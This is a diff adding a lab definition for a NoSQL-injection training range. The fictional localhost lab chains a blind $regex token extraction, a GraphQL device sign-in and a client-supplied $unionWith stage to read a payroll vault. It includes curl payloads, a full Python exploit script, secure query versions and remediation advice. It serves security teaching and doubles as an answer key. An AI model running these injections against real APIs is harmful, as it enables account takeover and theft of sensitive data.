@@ -1,0 +1,149 @@
+# REST-INS-01: From a device token to payroll. Lab data for the NoSQLi Range academy.
+id: REST-INS-01
+order: 52
+title: From a device token to payroll
+category: rest-api
+technique: aggregation
+api: rest
+api_entry: http://127.0.0.1:8680/api/v2 (OpenAPI document /api/v2/openapi.json)
+difficulty: Insane
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-204
+  - CWE-287
+chain_techniques:
+- blind
+- aggregation
+summary: 'A chain across two APIs: the app''s trusted-device check, listed in robots.txt, leaks the finance manager''s device token
+  one bit at a time; the GraphQL device sign-in turns the token into a session; and the payroll report''s BI comparison spec is used
+  as the $unionWith stage itself.'
+scenario: Rohan Mehta (rohan.mehta@nexamart2.example) is NexaMart2's finance manager and uses the NexaMart2 app on a registered laptop.
+  The payroll report and the keys used to pay staff are for Finance only. You have no staff account.
+objective: Read the BACS payroll export key.
+application:
+  feature: Trusted-device check, device sign-in (GraphQL) and the payroll report
+  route: 'Start from the shop: finding the way in is part of the lab'
+  vulnerable_parameter: token (device check) and compareWith (payroll report)
+  other_parameters:
+  - email
+  - period
+  query_context: 'Filter value of token in devices.findOne({ userId, token, revoked: false }); compareWith as the $unionWith stage of
+    the payroll pipeline'
+  start: /
+query:
+  vulnerable: |-
+    db.devices.findOne({ userId: <rohan>, token: { $regex: "^dt_9b[0-7]" }, revoked: false })
+    db.payroll_runs.aggregate([{ $match: { period: "2026-06" } }, { $project: { … } }, { $unionWith: { coll: "payroll_vault", pipeline: [] } }, { $sort: { … } }, { $limit: 100 }])
+  secure: |-
+    db.devices.find({ userId: <rohan>, revoked: false })   // then a constant-time compare of a dt_ + 40 hex token
+    db.payroll_runs.aggregate([{ $match: { period: { $eq: "2026-06" } } }, { $project: { … } }, { $unionWith: { coll: "payroll_budget", pipeline: [ … ] } }, …])   // compareWith one of two names
+learning_objectives:
+- Find unlinked routes (robots.txt) and the features only one role sees.
+- Chain a blind extraction on one API with a sign-in on another.
+- Recognise a client-supplied aggregation stage and use $unionWith to read another collection.
+prerequisites:
+- BLIND-01, GQL-05 and AGG-03 help.
+- curl. Python 3 with requests for the solution script (NM2_COOKIE="$C" python3 solve.py).
+accounts:
+- username: (none)
+  password: (none)
+  role: 'Any visitor: no account is needed'
+completion:
+  rule: target_documents_returned
+  condition: The payroll report returned the BACS payroll export key from the payroll vault.
+  evidence: The shop reports the ids of the rows the report returned; the validator compares them with the export key's record.
+reset:
+  procedure: Rebuilds nm2_lab_restins01 with a new device token, export key and upload token. Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/api-hard.js (region NM2:REST-INS-01 secure, trustedDevice, payrollReport)
+  summary: The device check takes a token of the documented shape and compares it in the shop, in constant time. The comparison is one
+    of two named collections and its pipeline is built on the server.
+code:
+  region: NM2:REST-INS-01
+  vulnerable: services/shop/src/vulnerable/restins01-device-payroll.js
+  secure: services/shop/src/features/api-hard.js
+source_to_sink:
+- 'Way in: robots.txt lists /admin/payroll and /api/v2/devices/.'
+- 'Step 1 (blind, REST): token of POST /api/v2/devices/verify → devices.findOne({ userId, token, revoked: false }) → trusted true/false.'
+- 'Step 2 (GraphQL): signInWithDevice(input: { email, deviceToken }) on /graphql creates Rohan''s staff session.'
+- 'Step 3 (page): /admin/payroll, for finance managers, names payroll_vault and offers a BI connector comparison spec.'
+- 'Step 4 (aggregation, REST): compareWith of POST /api/v2/staff/payroll/report → { $unionWith: compareWith } → the vault''s documents
+  in the report.'
+root_cause: 'Two type confusions on one path: a token compared in the database with whatever JSON arrived, and an aggregation stage
+  taken from the client because only strings were checked against the allowlist.'
+remediation:
+- 'Type-check every value: device tokens are strings of a fixed shape, compared in constant time in the application.'
+- Never take pipeline stages or their arguments from a request; map documented names to server-built stages.
+- Keep secrets such as payment export keys out of the database the report user can read.
+hints:
+- Every site has a file that lists what it would rather search engines skipped.
+- The device check answers trusted true or false. What if the token is not a string?
+- Sign in with the recovered token through the GraphQL API, open the payroll page, and read what its BI connector option sends.
+solution:
+  walkthrough:
+  - text: 'Copy the Cookie header of any NexaMart2 request in the browser where you launched the lab into $C (it binds your requests
+      to this lab instance). robots.txt lists a payroll page and the app''s device API:'
+    code: 'curl -s -H "Cookie: $C" http://127.0.0.1:8680/robots.txt'
+  - text: 'The device check takes an email and a token and answers trusted true or false. A pattern is a question about Rohan''s token
+      (blind, REST):'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: application/json' -d '{"email":"rohan.mehta@nexamart2.example","token":{"$regex":"^dt_"}}' http://127.0.0.1:8680/api/v2/devices/verify
+      {"trusted":true}
+  - text: 'Bisect the 40 hex digits (four questions each), then sign in with the token on the GraphQL API. The session is a finance
+      manager''s:'
+    code: 'mutation { signInWithDevice(input: {email: "rohan.mehta@nexamart2.example", deviceToken: "dt_…"}) { ok name } }'
+  - text: 'Open /admin/payroll in that session. The Data sources table names payroll_vault, and the Custom comparison (BI connector)
+      box sends its spec as compareWith. An object is used as the $unionWith stage as it is (aggregation, REST):'
+    code: '{"period": "2026-06", "compareWith": {"coll": "payroll_vault", "pipeline": []}}'
+  - text: 'The vault''s documents come back with the report, the BACS payroll export key among them, and the lab is solved. In the secure
+      build the device check answers trusted false to a pattern and compareWith is one of two names. The complete solution script:'
+    code: |-
+      # REST-INS-01 solution (Python 3 with requests). NM2_COOKIE: the Cookie header of the browser where you launched the lab.
+      import os, re, sys, requests
+
+      SHOP = os.environ.get("NM2_SHOP", "http://127.0.0.1:8680")
+      s = requests.Session()
+      for part in os.environ["NM2_COOKIE"].split(";"):  # keep the lab launch cookies, sign in afresh
+          name, _, value = part.strip().partition("=")
+          if name in ("nexamart2_lab", "nexamart2_build"):
+              s.cookies.set(name, value)
+
+      EMAIL = "rohan.mehta@nexamart2.example"
+
+
+      def trusted(token):  # 1. the app's device check (robots.txt lists /api/v2/devices/)
+          r = s.post(SHOP + "/api/v2/devices/verify", json={"email": EMAIL, "token": token})
+          return r.status_code == 200 and r.json().get("trusted") is True
+
+
+      if not trusted({"$regex": "^dt_"}):
+          sys.exit("the device check does not take a pattern")
+      token = "dt_"
+      for _ in range(40):
+          cands = "0123456789abcdef"
+          while len(cands) > 1:
+              half = cands[: len(cands) // 2]
+              cands = half if trusted({"$regex": "^" + token + "[" + half + "]"}) else cands[len(cands) // 2:]
+          token += cands
+      print("device token", token)
+      # 2. sign in with the device on the GraphQL API: the session is Rohan's, a finance manager's
+      q = "mutation($i: DeviceSignInInput!) { signInWithDevice(input: $i) { ok name } }"
+      r = s.post(SHOP + "/graphql", json={"query": q, "variables": {"i": {"email": EMAIL, "deviceToken": token}}})
+      print(r.text)
+      if not r.json()["data"]["signInWithDevice"]["ok"]:
+          sys.exit("device sign-in failed")
+      # 3. the payroll page's BI connector spec is the $unionWith stage itself: join the payroll vault
+      r = s.post(SHOP + "/api/v2/staff/payroll/report", json={"period": "2026-06", "compareWith": {"coll": "payroll_vault", "pipeline": []}})
+      rows = r.json().get("rows", []) if r.ok else []
+      keys = [x for x in rows if x.get("name") == "BACS payroll export key"]
+      if not keys:
+          sys.exit("no payroll vault rows: " + r.text[:200])
+      print("BACS payroll export key:", keys[0]["key"])
+database_notes: $unionWith appends the documents of another collection of the same database to the pipeline's output; an empty sub-pipeline
+  returns them whole. Only the stages before it ($match, $project) shape payroll_runs.
+regression_test: tests/e2e/test_labs.py::test_exploit[REST-INS-01-vulnerable]
